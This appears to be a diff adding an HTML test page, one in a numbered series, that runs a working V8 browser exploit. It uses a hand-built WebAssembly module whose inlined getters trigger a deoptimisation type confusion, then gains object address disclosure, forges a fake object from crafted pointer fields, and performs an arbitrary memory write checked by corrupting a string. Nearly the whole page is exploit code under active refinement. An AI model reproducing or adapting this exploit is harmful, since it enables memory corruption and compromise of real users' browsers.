@@ -1,0 +1,206 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T11 — global read before the callback call</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:15px monospace;padding:12px;white-space:pre-wrap}
+ .bad{color:#ff5555} .hi{color:#ffd54f}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T11 - identical to T07.2.1 except the two instructions in each getter body are
+// swapped: the global is read FIRST and the void callback call comes SECOND.
+//
+// Why: on the vehicle the armed i64 call returns `undefined`, which is what a
+// deopt materialise yields when the frame state it resolves to is the VOID one.
+// In the original module every getter is
+//        call env.callback   (env.callback : () -> (), i.e. void)
+//        global.get g_xxx
+// so a void call frame state sits immediately BEFORE the returned value and is a
+// plausible merge partner for the JSToWasmFrameStateFunctionInfo CSE that this
+// bug depends on.
+//
+//      original :  call cb ; global.get g   -> void frame right before the value
+//      T11      :  global.get g ; call cb   -> value produced before the void call
+//
+// The import set, signatures, exports, warm-up shape and the whole exploit around
+// it are untouched, so V8 inlining behaves exactly as it does for T07.2.1 and a
+// difference in outcome can only be attributed to the frame-state order.
+
+const out = document.getElementById("out");
+const log = (s, cls) => {
+  const el = document.createElement("span");
+  if (cls) el.className = cls;
+  el.textContent = "\n" + s;
+  out.appendChild(el);
+};
+const KEEP = [];
+// ?w=NNNN 覆盖预热次数（默认 90000，与 T07.2.1 一致）
+const W = (() => { const m = /[?&]w=(\d+)/.exec(location.search);
+  const v = m ? parseInt(m[1], 10) : 90000; return (v > 0 && v <= 400000) ? v : 90000; })();
+const ADDR_TRIES = 4;
+const MAX_ATTEMPTS = 8;
+
+// 与原模块完全相同的段结构，只有 code 段里两条指令的顺序不同
+//   type0 ()->()   type1 ()->externref   type2 ()->i64
+//   rr : global.get 0 ; call 0 ; end
+//   rl : global.get 1 ; call 0 ; end
+const wb = new Uint8Array([
+  0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
+  0x01,0x0c,0x03, 0x60,0x00,0x00, 0x60,0x00,0x01,0x6f, 0x60,0x00,0x01,0x7e,
+  0x02,0x10,0x01, 0x03,0x65,0x6e,0x76, 0x08,0x63,0x61,0x6c,0x6c,0x62,0x61,0x63,0x6b, 0x00,0x00,
+  0x03,0x03,0x02,0x01,0x02,
+  0x06,0x0b,0x02, 0x6f,0x01,0xd0,0x6f,0x0b, 0x7e,0x01,0x42,0x00,0x0b,
+  0x07,0x1b,0x04,
+    0x05,0x67,0x5f,0x72,0x65,0x66,0x03,0x00,   // g_ref  global 0
+    0x05,0x67,0x5f,0x69,0x36,0x34,0x03,0x01,   // g_i64  global 1
+    0x02,0x72,0x72,0x00,0x01,                  // rr     func 1
+    0x02,0x72,0x6c,0x00,0x02,                  // rl     func 2
+  0x0a,0x0f,0x02,
+    0x06,0x00,0x23,0x00,0x10,0x00,0x0b,   // rr: global.get 0 ; call 0
+    0x06,0x00,0x23,0x01,0x10,0x00,0x0b    // rl: global.get 1 ; call 0
+]);
+const wm = new WebAssembly.Module(wb);
+
+let salt = 0, hands = 0;
+
+function newHand() {
+  hands++;
+  const h = { armed: false, ap: null, ex: null };
+  const inst = new WebAssembly.Instance(wm, {
+    env: { callback: () => { if (h.armed) h.ap.deopt = 1; } }
+  });
+  h.ex = inst.exports;
+  KEEP.push(inst);
+  return h;
+}
+
+function addrHand(t) {
+  const h = newHand();
+  const ex = h.ex;
+  function A() {} function B() {}
+  Object.defineProperty(A.prototype, "x", { get: ex.rl, configurable: true });
+  Object.defineProperty(B.prototype, "x", { get: ex.rr, configurable: true });
+  const f = eval("(function af_" + (salt++) + "(o){return o.x;})");
+  const i = new A(), r = new B();
+  KEEP.push(A, B, f, i, r);
+  ex.g_ref.value = t;
+  ex.g_i64.value = 43n;
+  h.armed = false; h.ap = B.prototype;
+  for (let k = 0; k < W; k++) { f(i); f(i); f(r); }
+  f(i);
+  h.armed = true;
+  const x = f(r);
+  return typeof x === "bigint" ? x : null;
+}
+
+function addrOf(t) {
+  for (let n = 0; n < ADDR_TRIES; n++) {
+    let a = null;
+    try { a = addrHand(t); } catch (e) { a = null; }
+    if (a) return a;
+  }
+  return null;
+}
+
+function viewHand(addr) {
+  const h = newHand();
+  const ex = h.ex;
+  function A() {} function B() {}
+  Object.defineProperty(A.prototype, "x", { get: ex.rr, configurable: true });
+  Object.defineProperty(B.prototype, "x", { get: ex.rl, configurable: true });
+  const f = eval("(function mf_" + (salt++) + "(o){return o.x;})");
+  const r = new A(), i = new B();
+  KEEP.push(A, B, f, r, i);
+  ex.g_ref.value = { ph: 1 };
+  ex.g_i64.value = addr;
+  h.armed = false; h.ap = B.prototype;
+  for (let k = 0; k < W; k++) { f(r); f(r); f(i); }
+  f(r);
+  h.armed = true;
+  return f(i);
+}
+
+function putPtr(holder, field, P) { holder[field] = Number((P - 1n) >> 1n); }
+
+try {
+  const o = {};
+  const R = { f0: o, f1: o, f2: o, f3: o, f4: o, f5: o, f6: o, f7: o, f8: o, f9: o };
+  const STR = "ABCDEFGH";
+  KEEP.push(o, R, STR);
+  const EXPECT = String.fromCharCode(65,66,67,68,69,70,71,72);
+
+  const codesNow = () => { const a = []; for (let i = 0; i < STR.length; i++) a.push(STR.charCodeAt(i)); return a; };
+  const textOf = (a) => String.fromCharCode.apply(null, a);
+  log("warm-up calls per hand : " + W);
+  log("string before : \"" + textOf(codesNow()) + "\"");
+
+  const Ra = addrOf(R), Sa = addrOf(STR);
+  if (!Ra || !Sa) { log("NOT_REACHED: address disclosure unavailable (" + hands + " hands).", "bad"); throw 0; }
+  const Rt = Ra & ~1n, St = Sa & ~1n;
+  log("addresses     : R=0x" + Rt.toString(16) + " string=0x" + St.toString(16));
+  const fake = (Rt + 0xcn) | 1n;
+  log("fake address  : 0x" + fake.toString(16));
+
+  const val = 0x31B130;
+
+  function differsFromCopy(after) {
+    if (typeof after !== "string") return false;
+    if (after.length !== EXPECT.length) return true;
+    for (let i = 0; i < EXPECT.length; i++) if (after.charCodeAt(i) !== EXPECT.charCodeAt(i)) return true;
+    return false;
+  }
+
+  const handsForAddr = hands;
+  let confirmed = false, attempts = 0, trail = "", lastNote = "", firstKind = "";
+
+  for (let attempt = 1; attempt <= MAX_ATTEMPTS && !confirmed; attempt++) {
+    attempts = attempt;
+    putPtr(R, "f0", 0x0007185Dn);
+    putPtr(R, "f1", 0x000007BDn);
+    putPtr(R, "f2", ((St + 11n) & 0xffffffffn) | 1n);
+    putPtr(R, "f3", 0x09n);
+
+    let G = null, kind = "";
+    try {
+      G = viewHand(fake);
+      kind = (G === null) ? "null" : (typeof G === "object" ? "object" : typeof G);
+    } catch (e) { G = null; kind = "threw"; }
+    if (firstKind === "") firstKind = kind;
+
+    if (G === null || (typeof G !== "object" && typeof G !== "function")) {
+      trail += "v"; lastNote = "view unavailable (returned " + kind + ")"; continue;
+    }
+
+    try { G[0] = val; } catch (e) { trail += "w"; lastNote = "write rejected"; continue; }
+
+    let after;
+    try { after = String(STR); } catch (e) { trail += "r"; lastNote = "readback threw"; continue; }
+    if (differsFromCopy(after)) { confirmed = true; trail += "*"; }
+    else { trail += "0"; lastNote = "no effect"; }
+  }
+
+  let finalText;
+  try { finalText = String(STR); } catch (e) { finalText = "ERR:" + ((e && e.message) || e); }
+  log("module        : original signatures, global read BEFORE the void call", "hi");
+  log("hands used    : " + hands + " (" + handsForAddr + " address, " + (hands - handsForAddr) + " view)");
+  log("attempts      : " + attempts + "   trail: " + trail);
+  log("view returned : " + (firstKind || "(never reached)"));
+  if (lastNote && !confirmed) log("last failure  : " + lastNote, "bad");
+  log("string after  : \"" + finalText + "\"");
+  log("");
+  if (confirmed) {
+    log("RESULT: MEMORY WRITE CONFIRMED", "hi");
+    log("  => frame-state ORDER was the problem; use this module shape from now on", "hi");
+  } else if (firstKind === "bigint") {
+    log("RESULT: view returned a BigInt -> deopt did NOT fire (warm-up too short or lost)");
+    log("  if this happens at W=90000, the reordering killed inlining; report and stop");
+  } else if (firstKind === "undefined") {
+    log("RESULT: still undefined -> frame-state order is NOT the cause");
+  } else {
+    log("RESULT: no usable view (returned " + firstKind + ")");
+  }
+} catch (e) {
+  if (e !== 0) log("EXC: " + ((e && e.message) || e), "bad");
+}
+</script>
